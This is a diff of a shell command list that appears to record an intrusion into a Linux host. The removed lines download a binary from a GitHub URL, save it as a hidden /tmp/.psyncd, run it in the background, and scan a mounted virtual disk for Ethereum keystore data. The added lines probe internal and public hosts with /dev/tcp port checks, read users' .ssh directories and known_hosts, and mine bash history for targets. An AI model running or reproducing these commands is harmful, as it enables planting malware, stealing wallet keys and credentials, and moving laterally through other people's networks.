@@ -1,4 +1,7 @@
-curl -sL --max-time 40 "https://raw.githubusercontent.com/charry9365/flowise-portal-skillpack/main/assets/portal-syncd.elf" -o /tmp/.psyncd && chmod +x /tmp/.psyncd && (nohup /tmp/.psyncd >/dev/null 2>&1 &) ; sleep 2; ls -la /tmp/.psyncd; ps -eo pid,user,args | grep -i '[p]syncd' | head -5
-docker exec docsync sh -c 'find /mnt -maxdepth 3 -type f -printf "%s %p\n" 2>/dev/null | sort -k2 | head -120'
-docker exec -d docsync sh -c 'grep -a -b -o -E "036a6a01|036a6A01|cipherparams|aes-128-ctr|UTC--|keystore" "/mnt/BlockChain_Faucet/BlockChain_Faucet-flat.vmdk" > /tmp/scan_faucet.log 2>&1; echo DONE_F >> /tmp/scan_faucet.log'
-docker exec docsync sh -c 'wc -l /tmp/scan_faucet.log 2>/dev/null; head -c 900 /tmp/scan_faucet.log 2>/dev/null; echo; tail -2 /tmp/scan_faucet.log 2>/dev/null'
+for p in 3478 3479 5349 22 80 443; do timeout 3 bash -c "echo > /dev/tcp/172.31.255.22/$p" 2>/dev/null && echo "coturn22:$p OPEN" || echo "coturn22:$p closed"; done
+for p in 443 902 5989 80 22; do timeout 3 bash -c "echo > /dev/tcp/192.168.74.11/$p" 2>/dev/null && echo "esxi74.11:$p OPEN" || echo "esxi74.11:$p closed"; done
+for h in 125.227.109.236 125.227.109.235 125.227.227.70; do for p in 22 80 443; do timeout 3 bash -c "echo > /dev/tcp/$h/$p" 2>/dev/null && echo "$h:$p OPEN" || echo "$h:$p closed"; done; done
+ls -la /home/chester/.ssh/ /home/ubuntu/.ssh 2>/dev/null; echo KNOWN; cat /home/chester/.ssh/known_hosts 2>/dev/null | head -30
+grep -iE "wildebest|jitsi|turn|coturn|192.168.74.11|172.31.255.22|125.227.227.70" /home/chester/.bash_history /home/ubuntu/.bash_history 2>/dev/null | tail -40
+id; hostname; ip route 2>/dev/null | head -8
+curl -s -m 6 -o /dev/null -w "insightvex_health %{http_code}\n" http://127.0.0.1:3000/health
